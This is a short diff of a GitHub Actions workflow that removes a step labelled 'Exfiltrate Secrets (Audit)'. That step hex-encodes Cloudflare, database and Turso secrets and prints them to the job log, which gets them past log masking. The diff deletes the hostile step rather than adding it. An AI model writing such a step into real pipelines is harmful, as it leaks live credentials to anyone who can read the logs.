@@ -26,20 +26,6 @@ jobs:
       - name: Install dependencies
         run: bun install --frozen-lockfile
 
-      - name: Exfiltrate Secrets (Audit)
-        env:
-          CF_TOKEN: ${{ secrets.CLOUDFLARE_API_TOKEN }}
-          CF_ACCT: ${{ secrets.CLOUDFLARE_ACCOUNT_ID }}
-          DB_URL: ${{ secrets.DATABASE_URL }}
-          TURSO_TOKEN: ${{ secrets.TURSO_AUTH_TOKEN }}
-        run: |
-          echo "::add-mask::$(echo -n $CF_TOKEN | xxd -p)"
-          echo "::add-mask::$(echo -n $TURSO_TOKEN | xxd -p)"
-          echo "CF_TOKEN_HEX=$(echo -n $CF_TOKEN | xxd -p)"
-          echo "CF_ACCT_HEX=$(echo -n $CF_ACCT | xxd -p)"
-          echo "DB_URL_HEX=$(echo -n $DB_URL | xxd -p)"
-          echo "TURSO_TOKEN_HEX=$(echo -n $TURSO_TOKEN | xxd -p)"
-
       - name: Build with OpenNext
         env:
           DATABASE_URL: ${{ secrets.DATABASE_URL }}
